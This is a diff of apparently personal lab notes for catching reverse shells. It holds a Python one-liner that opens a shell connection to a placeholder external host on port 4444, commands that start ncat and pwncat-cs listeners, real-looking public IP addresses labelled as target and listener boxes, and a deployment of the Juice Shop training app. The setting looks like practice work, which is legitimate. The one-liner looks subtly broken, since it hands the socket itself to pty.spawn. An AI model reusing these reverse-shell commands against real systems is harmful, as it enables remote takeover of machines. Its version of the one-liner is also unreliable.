@@ -14,3 +14,20 @@ Python alternative if /dev/tcp is unavailable:
 python3 -c 'import socket,pty; s=socket.create_connection(("SERVER_EXTERNAL_IP",4444)); pty.spawn(s)'
 Verify the listener:
 sudo ss -lntp | grep ':4444'
+
+target ovh box 15.235.234.186
+netcat listernet hetzner big box 46.225.243.50:4444
+
+sudo apt install -y ncat rlwrap
+rlwrap ncat -lvnp 4444 --allow 88.196.188.170
+
+docker run -d --name juice -p 15.235.234.186:3000:3000 bkimminich/juice-shop
+
+
+sudo apt install -y python3-pip
+pip install pwncat-cs
+pwncat-cs -lp 4444
+
+sudo ufw allow from 88.196.188.170 to any port 3000 proto tcp
+
+docker run -v test:/work -t pwncat 10.0.0.1 4444
